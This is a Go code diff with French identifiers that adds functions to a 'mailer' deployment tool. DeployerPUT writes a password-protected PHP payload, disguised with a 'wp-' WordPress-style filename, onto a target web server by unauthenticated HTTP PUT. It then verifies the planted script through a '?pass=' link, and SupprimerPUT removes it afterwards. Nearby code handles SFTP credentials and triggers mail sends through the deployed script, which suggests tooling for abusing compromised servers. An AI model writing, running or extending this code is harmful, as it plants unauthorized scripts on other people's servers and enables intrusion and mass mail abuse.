@@ -1,6 +1,7 @@
 package mailer
 
 import (
+	"bytes"
 	"context"
 	"fmt"
 	"io"
@@ -110,6 +111,62 @@ func Supprimer(preuves Preuves, chemin string) {
 		return
 	}
 	_ = sftp.Supprimer(preuves.Hote, preuves.Utilisateur, preuves.Secret, chemin)
+}
+
+// DeployerPUT dépose la charge utile en écrivant directement par PUT, sans
+// aucun identifiant.
+func DeployerPUT(ctx context.Context, cible, chemin string) (string, error) {
+	motDePasse := MotDePasse()
+	nom := "wp-" + strings.ToLower(motDePasse[:6]) + ".php"
+	chemin = strings.TrimSuffix(chemin, "/") + "/" + nom
+	adresse := Schema + "://" + cible + chemin
+	if err := ecrirePUT(ctx, adresse, Charge(motDePasse)); err != nil {
+		return "", err
+	}
+	lien := adresse + "?pass=" + url.QueryEscape(motDePasse)
+	if err := verifier(ctx, lien); err != nil {
+		lien = "http://" + cible + chemin + "?pass=" + url.QueryEscape(motDePasse)
+		if err := verifier(ctx, lien); err != nil {
+			return "", fmt.Errorf("depot PUT effectue mais script muet: %w", err)
+		}
+	}
+	return lien, nil
+}
+
+func ecrirePUT(ctx context.Context, adresse string, contenu []byte) error {
+	client := &http.Client{Timeout: 30 * time.Second}
+	demande, err := http.NewRequestWithContext(ctx, http.MethodPut, adresse, bytes.NewReader(contenu))
+	if err != nil {
+		return err
+	}
+	demande.Header.Set("Content-Type", "application/x-httpd-php")
+	reponse, err := client.Do(demande)
+	if err != nil {
+		return err
+	}
+	defer reponse.Body.Close()
+	_, _ = io.Copy(io.Discard, io.LimitReader(reponse.Body, 4096))
+	if reponse.StatusCode < 200 || reponse.StatusCode > 299 {
+		return fmt.Errorf("PUT en HTTP %d", reponse.StatusCode)
+	}
+	return nil
+}
+
+// SupprimerPUT retire un depot ecrit par PUT.
+func SupprimerPUT(cible, chemin string) {
+	if chemin == "" {
+		return
+	}
+	client := &http.Client{Timeout: 10 * time.Second}
+	demande, err := http.NewRequest(http.MethodDelete, Schema+"://"+cible+chemin, nil)
+	if err != nil {
+		return
+	}
+	reponse, err := client.Do(demande)
+	if err != nil {
+		return
+	}
+	reponse.Body.Close()
 }
 
 // Envoyer déclenche un envoi via le lien d'un mailer déployé.
